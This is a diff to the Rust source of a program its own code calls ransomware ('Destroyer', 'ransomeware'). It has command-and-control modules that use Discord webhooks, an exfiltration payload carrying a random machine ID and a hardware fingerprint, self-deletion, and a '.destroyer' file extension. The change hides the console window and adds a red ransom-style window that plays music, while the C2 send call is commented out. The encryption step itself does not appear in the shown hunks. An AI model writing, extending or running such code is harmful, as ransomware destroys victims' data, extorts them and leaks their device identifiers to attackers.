@@ -1,15 +1,19 @@
-// #![windows_subsystem = "windows"] // Uncomment to link as a GUI-subsystem PE (no console window)
+#![windows_subsystem = "windows"]
 mod c2;
 mod pkg;
 
 use crate::c2::c2_manager::{C2, ExfilPayload};
 use crate::c2::discord::{DiscordWebhook , DiscordChannel};
 use crate::c2::fallback::Fallback;
-use std::os::windows::thread;
-// use fluxencrypt::{env, keys::private_key};
+use crate::gui::window::GuiWindow;
+
 use std::path::{Path, PathBuf};
 use std::time::Duration;
 use zeroize::Zeroize;
+use eframe::egui::Color32;
+
+mod gui;
+// use fluxencrypt::{env, keys::private_key};
 // use fluxencrypt::{Config, HybridCipher, env};
 // use fluxencrypt::keys::{KeyPair, private_key, public_key};
 
@@ -67,7 +71,7 @@ impl Destroyer {
             encrypted_key_path,
             gen_file_extension,
             exfil_payload: ExfilPayload {
-                machine_identifier : pkg::random_hex(64),
+                machine_identifier : pkg::random_hex(32),
                 machine_hardware_id : device_fingerprint::generate()
             },
         }
@@ -82,8 +86,15 @@ impl Destroyer {
             Destroyer::self_removing();
         }
 
-        self.send_to_c2();
-        Destroyer::self_removing();
+
+        // self.send_to_c2();
+        let gui = GuiWindow::new(
+            self.exfil_payload.machine_identifier.clone(),
+            Color32::from_rgb(255, 40, 40),
+        );
+        gui.play_music();
+        gui.build_gui();
+
     }
 
     fn self_removing() {
@@ -135,8 +146,7 @@ fn main() {
         "test".to_string(),
         ".destroyer".to_string()
     );
-
     
     ransomeware.run();
-    std::thread::sleep(Duration::from_secs(5));
+    std::thread::sleep(Duration::from_secs(50000));
 }
